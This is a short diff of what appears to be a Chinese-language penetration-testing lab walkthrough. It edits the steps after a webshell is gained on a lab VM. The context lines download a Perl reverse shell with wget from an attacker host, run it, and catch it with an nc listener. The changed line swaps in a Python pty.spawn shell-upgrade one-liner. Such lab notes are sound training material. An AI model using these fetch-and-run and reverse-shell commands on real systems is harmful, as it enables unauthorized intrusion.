@@ -47,8 +47,7 @@ http://192.168.56.101:8080/webshell/index.jsp 就是我们的shell页面
 - wget -O /tmp/shell.pl http://192.168.56.1:8000/pl.pl
 - perl /tmp/shell.pl
 - 正在用nc监听的本机会得到一个命令提示符
-- echo "import pty; pty.spawn('/bin/bash')" > /tmp/asdf.py ; python /tmp/asdf.py 得到bash
-
+- python -c ‘import pty; pty.spawn(“/bin/sh”)’
 
 
 
